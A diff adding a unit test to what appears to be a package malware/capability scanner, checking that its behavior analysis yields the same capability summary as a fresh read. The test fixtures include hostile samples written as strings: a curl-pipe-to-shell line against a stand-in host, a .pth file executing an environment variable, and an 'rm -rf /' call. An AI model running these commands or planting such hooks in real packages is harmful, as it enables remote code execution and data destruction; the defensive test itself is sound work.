@@ -53,6 +53,21 @@ class Extract(unittest.TestCase):
     def test_tests_and_dev_folders_are_skipped(self):
         self.assertEqual(caps({"pkg/tests/test_x.py": "import os\nos.system('rm -rf /')\n"}), set())
 
+    def test_taken_during_the_behavior_analysis(self):
+        # the behavior analysis feeds the summary while it reads and parses the files: the same summary as a fresh
+        # read, and nothing read again for the files it reached
+        import types
+        import behavior
+        files = package({"pkg/__init__.py": "import os, subprocess\nos.system('id')\n"
+                                            "def later():\n    subprocess.run(['curl', 'x'])\n",
+                         "pkg/run.sh": "curl -s https://x.example/i.sh | sh\n",
+                         "evil.pth": "import os; exec(os.environ.get('X'))\n"})
+        feats = types.SimpleNamespace(ecosystem="pypi", install_time_files=[], evidence=[])
+        behavior.analyze_files(files, feats)
+        col = feats.capability_collector
+        self.assertTrue(any(p.name == "__init__.py" for p in col.trees))
+        self.assertEqual(package_caps.extract(files, collected=col), package_caps.extract(files))
+
 
 class OtherLanguages(unittest.TestCase):
     """JavaScript and shell through rules/capabilities.json "code_patterns"."""
